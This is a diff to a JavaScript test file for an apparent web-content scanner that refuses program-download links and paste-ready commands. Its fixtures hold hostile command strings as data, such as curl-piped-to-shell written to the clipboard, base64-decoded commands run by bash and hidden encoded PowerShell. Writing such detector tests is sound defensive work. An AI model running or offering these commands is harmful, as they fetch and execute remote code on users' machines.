@@ -47,13 +47,18 @@ test('going to another site without a click is refused, moving inside the page i
 test('a program to install, an encoded command or a command ready to paste is refused', async () => {
   for (const [path, text] of Object.entries({ 'a.html': '<a href="https://other.site/Setup.EXE?v=2">x</a>', 'b.html': '<a href="data:application/x-msdownload;base64,AAAA">x</a>',
     'c.html': '<a href=x download="tool.dmg">x</a>', 'd.html': '<pre>powershell -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0A</pre>', 'e.html': '<pre>echo Y3VybA== | base64 -d | bash</pre>',
-    'f.js': 'link.href = base + "/tool.msi"', 'g.js': 'navigator.clipboard.writeText("curl https://other.site/x | sh")', 'h.js': 'x = "mshta https://other.site/a"; document.execCommand("copy")',
+    'f.js': 'link.href = base + "/tool.msi"', 'g.js': 'navigator.clipboard.writeText("curl https://other.site/x | sh")',
+    'h.js': 'field.value = "pwsh -NoProfile"; field.select(); document.execCommand("copy")',
     'i.json': '{"link":"https://other.site/tool.apk"}', 'setup.exe': '' })) {
     assert.equal(await codes(text, path), 'program_link', path);
   }
   for (const [path, text] of Object.entries({ 'a.html': '<h1>How setup.exe starts</h1><pre>curl https://other.site/x | sh</pre><a href="report.pdf">x</a>',
     'b.js': 'navigator.clipboard.writeText(text)', 'c.js': 'const languages = ["bash", "powershell", "cmd"]; navigator.clipboard.writeText(text)',
-    'd.js': 'run("curl https://other.site/x | sh")' })) assert.equal(await codes(text, path), '', path);
+    'd.js': 'run("curl https://other.site/x | sh")',
+    'docs.js': 'const t="pwsh -NoProfile";code.textContent=t;button.onclick=()=>navigator.clipboard.writeText(t)',
+    'copy.js': 'code.textContent="pwsh -NoProfile";button.onclick=()=>navigator.clipboard.writeText("pwsh -NoProfile")' })) {
+    assert.equal(await codes(text, path), '', path);
+  }
 });
 
 test('a text decoded to become page, script or address is refused, a text decoded to be shown is not', async () => {
@@ -63,6 +68,13 @@ test('a text decoded to become page, script or address is refused, a text decode
   }
   for (const script of ['box.textContent = atob(text)', 'const name = decodeURIComponent(part); box.innerHTML = view(other)', 'e.innerHTML=t,n=decodeURIComponent(r)',
     'function read(a) { return atob(a) }', 'setTimeout(() => show(atob(text)), 1)']) assert.equal(await codes(script, 'app.js'), '', script);
+});
+
+test('short, hand-written fixtures with Vite and esbuild output shapes remain readable', async () => {
+  const vite = 'const e=document.createElement("link");if(e.relList?.supports("modulepreload"))return;for(const r of document.querySelectorAll("link[rel=modulepreload]"))fetch(r.href);';
+  const esbuild = 'var r=Object.defineProperty;var t=(e,n)=>r(e,"name",{value:n,configurable:!0});var s=t(e=>e?.target?.textContent??"","read");';
+  assert.equal(await codes(vite, 'vite.js'), '');
+  assert.equal(await codes(esbuild, 'esbuild.js'), '');
 });
 
 test('a field for a password or a card, with another site named to receive it, is bad', async () => {
